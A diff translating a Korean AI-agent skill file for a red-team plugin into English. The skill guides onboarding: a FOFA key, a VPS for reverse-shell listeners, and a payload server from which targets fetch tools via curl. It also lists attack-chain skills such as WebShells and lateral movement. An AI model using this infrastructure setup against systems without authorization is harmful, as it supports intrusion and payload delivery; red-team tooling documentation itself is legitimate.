@@ -1,99 +1,91 @@
 ---
 name: redteam-setup
-description: 최초 사용 안내: FOFA_KEY 와 VPS 로그인 방식 제공을 유도하고, 통로 가용성을 검증하며, 강등 기준을 제시한다(도구 체인은 툴박스 첨부로 필요 시 확보)
-whenToUse: 사용자가 레드팀 모드를 처음 쓸 때; 또는 redteam_preflight 가 onboarding.incomplete 를 보고하거나 broken 스킬이 있을 때; 또는 사용자가 "환경 설정이 안 됐다" "도구 좀 설치해 달라" 고 말할 때
+description: First-time setup guide: collect FOFA_KEY and VPS login details, verify channel availability, and define fallback criteria (the toolchain is obtained separately via the toolkit archive as needed)
+whenToUse: When the user uses redteam mode for the first time; or when redteam_preflight reports onboarding.incomplete or broken skills; or when the user says the environment is not configured or asks to install tools
 role: plan
 enabled: true
 ---
 
-# 최초 사용 안내(환경을 한 번에 갖춘다)
+# First-Time Setup Guide (Configure the Environment in One Pass)
 
-**발동 조건**(하나라도 해당하면 이 스킬을 실행한다. 건너뛰지 않는다):
-- `redteam_preflight` 반환에서 `onboarding.complete=false`;
-- preflight 에 `broken` 스킬이 있고 그 이유가 "환경 변수 없음" 또는 "VPS 가 아직 자리표시자"일 때;
-- 사용자가 레드팀 모드에 처음 들어왔거나, "환경/도구가 설정되지 않았다" 고 분명히 말할 때.
+**Trigger conditions** (run this skill if any of the following apply; do not skip):
+- `redteam_preflight` returns `onboarding.complete=false`;
+- preflight reports `broken` skills due to missing environment variables or an unconfigured VPS placeholder;
+- the user is entering redteam mode for the first time, or explicitly states that the environment/tools are not configured.
 
-**핵심 원칙**: **한 번에 끝까지 말하고, 한 번에 다 요구한다**. 짜내듯 조금씩 사용자에게 계속 요구하지 않는다 — 이것이 이 안내가 존재하는 유일한 이유다.
+**Core principle**: **Explain everything upfront and ask for everything in one pass.** Do not drip-feed requests to the user one item at a time — avoiding that is the entire purpose of this guide.
 
-## 1. 먼저 "툴박스"가 있는지 확인한다(npm 판에는 기본적으로 없다)
+## 1. Check Whether the "Toolkit" Is Present (Not Bundled in the npm Edition)
 
-npm 판 `dsh-redteam-mode` 는 **도구 설치 스크립트와 공격 체인 스킬 9개를 패키지에 함께 배포하지 않는다**(터널 / 자격 증명 /
-WebShell / 리버스 셸 / 횡적 이동 / 무단 익스플로잇). 이유: npm 의 배포 시 자동 심사는
-"패키지가 설치 후 침투용 바이너리를 자동으로 내려받는다" 를 악성 행위 특징으로 판정하고, 패키지 전체를 Blocked 처리한다.
+The npm edition of `dsh-redteam-mode` **does not bundle the tool installer script or the 9 attack-chain skills** (tunnels / credentials / WebShell / reverse shells / lateral movement / unauthorized-access exploitation). Reason: npm's automated publish review flags packages that automatically download penetration-testing binaries on install as malicious behavior and blocks the entire package.
 
-- `$DSH_HOME/redteam/setup.sh` 가 **있다**(툴박스를 직접 받았거나 npm 이 아닌 설치) → 아래 1, 2절을 그대로 따른다;
-- **없다**(`redteam_preflight` 반환의 `onboarding.setup_script.exists=false`) → 먼저 프로젝트
-  GitHub Release 에서 `dsh-redteam-mode-<버전>-toolkit.tar.gz` 를 내려받고, 압축을 푼 뒤 그 안의 README 에 따라
-  **사용자가 직접 실행**하고, 이어서 3절에서 `FOFA_KEY` 와 VPS 를 수동으로 설정한다;
-- **둘 다 하지 않아도** 된다: 이 패키지에 포함된 정찰/탐지 계열 스킬 14개(`fofa-recon` / `active-scan` /
-  `nuclei-scan` / `web-fingerprint` / `dir-bruteforce` 등)만으로도 작업은 가능하다. 다만 착지가 필요한 성과는 얻지 못한다.
+- `$DSH_HOME/redteam/setup.sh` **exists** (the toolkit was obtained directly or installed outside npm) → follow Sections 1 and 2 below directly;
+- **does not exist** (`redteam_preflight` returns `onboarding.setup_script.exists=false`) → have **the user manually download** `dsh-redteam-mode-<version>-toolkit.tar.gz` from the project's GitHub Release, extract it, follow its bundled README directly, and then configure `FOFA_KEY` and the VPS manually per Section 3;
+- **Neither is strictly required**: the 14 reconnaissance/detection skills bundled in this package (`fofa-recon` / `active-scan` / `nuclei-scan` / `web-fingerprint` / `dir-bruteforce`, etc.) work on their own, though objectives requiring host landing cannot be completed.
 
-> **레드라인**: 이 플러그인은 **사용자 대신 어떤 보안 도구도 내려받거나 설치하지 않는다**. 무엇이 필요한지, 어디서 얻는지 설명하고, 사용자가 직접 받아 직접 실행한다.
+> **Red line**: This plugin **never downloads or installs any security tool on the user's behalf**. Explain what is needed and where to get it; the user downloads and runs it themselves.
 
-## 2. 사용자에게 무엇을 요구할지(한 번에 다 나열하고, "왜"와 "어디에"를 함께 말한다)
+## 2. What to Request from the User (List Everything at Once with "Why" and "Where")
 
-| 요구 사항 | 왜 필수인가 | 어디에 넣는가 | 없으면 어떻게 되는가 |
+| Requirement | Why It Is Required | Where It Goes | Impact If Missing |
 | --- | --- | --- | --- |
-| **FOFA_KEY** | 자산 매핑(`fofa-recon`)이 이것으로 기관의 인터넷 자산 면을 펼친다; 없으면 crt.sh + 서브도메인 열거에만 의존해야 하므로 **주변 자산과 미신고 자산이 대량으로 누락된다** | 환경 변수 `FOFA_KEY`, 또는 `$DSH_HOME/.env` 에 기록(스크립트가 대신 써 준다) | 매핑 능력 강등: 자산을 다 찾지 못해 → 이후 네 단계 모두 영향을 받는다 |
-| **VPS 로그인 방식**(`user@ip` + 개인 키 경로) | 리버스 셸은 반드시 **공인망에서 제어 가능한 호스트**로 착지해야 한다; 페이로드 전달과 터널 중계도 이것에 의존한다 | `REDTEAM_VPS_HOST`(`사용자@호스트`) / `REDTEAM_VPS_KEY`(개인 키 경로, 기본 `$DSH_HOME/redteam/toolkit/vps/id_rsa`) | 서버 권한을 못 얻고, 페이로드를 전달하지 못하며, 내부망에 들어가지 못한다 |
-| (선택) 매핑 플랫폼 key | Quake / Hunter / ZoomEye 는 FOFA 결과와 차이가 커서 교차 확인으로 자산을 더 찾을 수 있다 | 환경 변수, 필요 시 | 교차 검증 한 갈래가 줄어든다 |
-| (선택) apt 설치 허용 | 시스템 도구 보충 | 사용자가 직접 `sudo apt install …` 실행 | 관련 스킬 강등 |
+| **FOFA_KEY** | Asset mapping (`fofa-recon`) uses it to enumerate the organization's internet-facing footprint; without it, discovery falls back to crt.sh + subdomain enumeration and **misses large numbers of peripheral and unregistered assets** | Environment variable `FOFA_KEY`, or written to `$DSH_HOME/.env` (the script can write it) | Degraded asset discovery: incomplete asset coverage impacts all four downstream stages |
+| **VPS login details** (`user@ip` + private key path) | Reverse shells must land on a **publicly reachable, controlled host**; payload hosting and tunnel relays also depend on it | `REDTEAM_VPS_HOST` (`user@host`) / `REDTEAM_VPS_KEY` (private key path, default `$DSH_HOME/redteam/toolkit/vps/id_rsa`) | Cannot obtain server shells, host payloads, or pivot into internal networks |
+| (Optional) Additional mapping platform keys | Quake / Hunter / ZoomEye differ significantly from FOFA and cross-checking uncovers additional assets | Environment variables, as needed | One fewer cross-verification source |
+| (Optional) Permission for apt installs | Supplement missing system utilities | User runs `sudo apt install …` directly | Dependent skills run degraded |
 
-**말하기 요령**: 나열한 뒤 **사용자가 채울 때까지 기다린다**. "일단 강등안으로 시작하겠다" 고 얼버무리지 않는다 — 사용자가 "지금 조건대로 그냥 진행하라" 고 분명히 말한 경우만 예외다.
+**Communication rule**: After listing these items, **wait for the user to supply them**. Do not gloss over gaps with "I'll just start in degraded mode" — proceed degraded only if the user explicitly says to continue with the current setup.
 
-**주의**: 사용자의 key 는 **저장소에 쓰지 않고, 보고서에 붙이지 않고, `redteam_chain_add` 의 `tool` 필드에도 나타나지 않게** 한다.
-`$DSH_HOME/.env` 에 기록하면 된다(스크립트가 이미 `chmod 600` 을 걸어 둔다).
+**Caution**: Never commit user keys to the repository, paste them into reports, or include them in the `tool` field of `redteam_chain_add`. Store them only in `$DSH_HOME/.env` (the setup script already enforces `chmod 600`).
 
-### FOFA_KEY 를 받는 방법(사용자를 안내할 수 있어야 한다)
-1. <https://fofa.info> 에 로그인 → 오른쪽 위 아바타 → **개인 센터 → API Key**;
-2. 개인 요금제 한도: 월 10,000회 조회, 1초에 1회 동시( **스크립트와 스킬 모두 1초 1회로 제한한다. 올리지 않는다**. 초과하면 45012 차단이 걸린다);
-3. 받은 뒤 자체 점검: `curl -s "https://fofa.info/api/v1/info/my?key=<KEY>"` —— `"error":false` 가 나오면 유효하다.
+### How to Obtain `FOFA_KEY` (Be Ready to Guide the User)
+1. Sign in to <https://fofa.info> → top-right avatar → **Personal Center → API Key**;
+2. Personal plan limits: 10,000 queries/month, 1 request/second concurrency (**both scripts and skills cap at 1 req/s — do not increase this**, or error 45012 rate-limiting will trigger);
+3. Self-check after obtaining it: `curl -s "https://fofa.info/api/v1/info/my?key=<KEY>"` — valid if `"error":false` is returned.
 
-### VPS 를 준비하는 방법(사용자를 안내할 수 있어야 한다)
-- **공인망에서 도달 가능한** Linux VPS 한 대(1코어 1GB 면 충분), 보안 그룹 허용: `22`(SSH), `9000-9999`(리버스 셸 리스닝 구간), `9100`(페이로드 배포);
-- SSH 개인 키를 생성해 `$DSH_HOME/redteam/toolkit/vps/id_rsa` 에 두고, 권한은 반드시 `chmod 600`;
-- 연결 확인: `ssh -i <개인 키> <user>@<ip> 'echo ok'`;
-- **페이로드 배포 서비스**: VPS 의 `~/payload` 디렉터리 + `python3 -m http.server 9100`(tmux 상주),
-  대상 머신에서 `curl http://<ip>:9100/fscan` 으로 도구를 바로 가져올 수 있다.
+### How to Prepare the VPS (Be Ready to Guide the User)
+- One **publicly reachable** Linux VPS (1 vCPU / 1 GB RAM is sufficient), with security group rules allowing `22` (SSH), `9000-9999` (reverse shell listener range), and `9100` (payload delivery);
+- Place the SSH private key at `$DSH_HOME/redteam/toolkit/vps/id_rsa` with strict permissions (`chmod 600`);
+- Verify connectivity: `ssh -i <private_key> <user>@<ip> 'echo ok'`;
+- **Payload hosting service**: `~/payload` directory on the VPS + `python3 -m http.server 9100` (persistent inside tmux), so targets can pull tools directly via `curl http://<ip>:9100/fscan`.
 
-## 3. 설정 후 검증(끝까지 해야 안내가 성공이다)
+## 3. Post-Configuration Verification (Setup Is Complete Only After Verification)
 
-항목마다 실측한다. **"파일이 존재한다" 만 보지 않는다**:
+Verify each item directly — **do not rely solely on file existence**:
 
 ```bash
-# 1) FOFA key 유효
+# 1) Verify FOFA key validity
 curl -s "https://fofa.info/api/v1/info/my?key=$FOFA_KEY" | grep -o '"error":[a-z]*'
 
-# 2) VPS 도달 가능(페이로드 서비스가 도는지는 툴박스의 점검 스크립트가 담당한다)
+# 2) Verify VPS reachability (the toolkit's check script verifies whether the payload service is running)
 ssh -i $DSH_HOME/redteam/toolkit/vps/id_rsa -o BatchMode=yes <user>@<ip> 'echo ok'
 
-# 3) 스킬 레지스트리 확인
-#     redteam_preflight 로 재확인하고, available 목록에 실제로 어떤 스킬이 있는지 본다
+# 3) Verify the skill registry
+#    Re-run redteam_preflight and inspect which skills actually appear in the available list
 ```
 
-> 도구 바이너리와 nuclei 템플릿 라이브러리의 점검은 툴박스의 `redteam-setup.sh --check` 가 담당한다
-> (npm 판에는 그 스크립트가 없으므로 1절을 본다).
-## 4. 마지막 단계: 완료 표식을 남기고 재확인
+> Verification of tool binaries and nuclei templates is handled by the toolkit's `redteam-setup.sh --check` (not present in the npm edition; see Section 1).
 
-설정을 채운 뒤 완료 표식을 남긴다(툴박스 스크립트가 있으면 `--yes` 로 자동 기록되고, 없으면 직접 기록한다):
+## 4. Final Step: Write the Completion Marker and Re-Check
+
+After populating the configuration, write the completion marker (the toolkit script writes this automatically with `--yes`; otherwise write it manually):
 
 ```bash
 mkdir -p "$DSH_HOME/redteam" && date -Is > "$DSH_HOME/redteam/.setup-complete"
 ```
 
-그다음 **`redteam_preflight` 를 한 번 더 실행**해 다음을 확인한다: `onboarding.complete=true`, `broken` 이 비어 있거나 사용자가 명시적으로 강등을 수용한 항목만 남아 있음.
-최종 결론을 "쓸 수 있는 것 / 빠진 것 / 빠진 것의 영향" 세 가지로 사용자에게 보고한다.
+Next, **run `redteam_preflight` again** to confirm `onboarding.complete=true` and that `broken` is either empty or contains only items whose degradation the user explicitly accepted.
+Summarize the final state to the user in three parts: **available / missing / impact of missing items**.
 
-**`$DSH_HOME/.env` 를 고친 뒤에는 반드시 dsh web 을 재시작해야 한다**. 그러지 않으면 현재 프로세스가 새 환경 변수를 읽지 못한다——
-이 단계는 사용자에게 분명히 알려야 한다(에이전트가 대신 재시작할 수 없다).
+**After editing `$DSH_HOME/.env`, `dsh web` must be restarted** so the running process picks up the new environment variables — inform the user explicitly (the agent cannot restart it on their behalf).
 
-## 5. 사용자가 특정 리소스를 주지 않을 때(강등 기준)
+## 5. When the User Declines to Provide Certain Resources (Degradation Criteria)
 
-| 빠진 것 | 강등 방안 | 사용자에게 반드시 알려야 할 제한 |
+| Missing Resource | Fallback Plan | Limitations That Must Be Disclosed to the User |
 | --- | --- | --- |
-| FOFA_KEY | crt.sh 인증서 투명성 + `passive-recon` + `recon-pipeline`(subfinder/ksubdomain/dnsx) + 검색 엔진과 신고 정보 | **자산 수집이 불완전**하다. 미신고/주변 자산이 누락되고, 득점 상한이 영향을 받는다 |
-| VPS | 착지가 필요 없는 성과만 수행(계정 권한, 데이터, 무단 접근, WebShell 납품) | **서버 권한을 못 얻고 내부망에 들어가지 못한다**. `boundary`/`internal`/`central-system` 계열 득점 항목은 사실상 포기한다 |
-| 시스템 도구(nuclei 등) | 툴박스의 대체품 사용(httpx/subfinder 는 남아 있다) | 취약점 발견 능력이 크게 떨어지고 Nday 탐지가 사실상 마비된다 |
-| 전부 없음 | 순수 수동 정보 수집과 자산 정리만 수행 | 이번에는 정보 수집 단계까지만 가능하다는 점을 사용자에게 분명히 알린다 |
+| `FOFA_KEY` | crt.sh Certificate Transparency + `passive-recon` + `recon-pipeline` (subfinder/ksubdomain/dnsx) + search engines and filing records | **Incomplete asset coverage**; unregistered and peripheral assets will be missed, lowering the score ceiling |
+| VPS | Pursue only outcomes that require no host landing (account access, data exposure, unauthorized access, WebShell delivery) | **Cannot obtain server shells or enter internal networks**; `boundary`/`internal`/`central-system` scoring items are effectively unavailable |
+| System tools (nuclei, etc.) | Use toolkit alternatives (httpx/subfinder remain available) | Vulnerability discovery capability drops sharply and N-day detection is largely disabled |
+| Everything missing | Pure passive information gathering and asset inventory only | Clearly inform the user that this engagement can proceed only through the recon stage |
 
-**강등 결정은 보고에 적는다**: 사용자는 이번 작업이 어떤 조건에서 수행되었는지 알아야 한다.
+**Record all degradation decisions in the report**: the user must know the exact conditions under which the engagement was run.
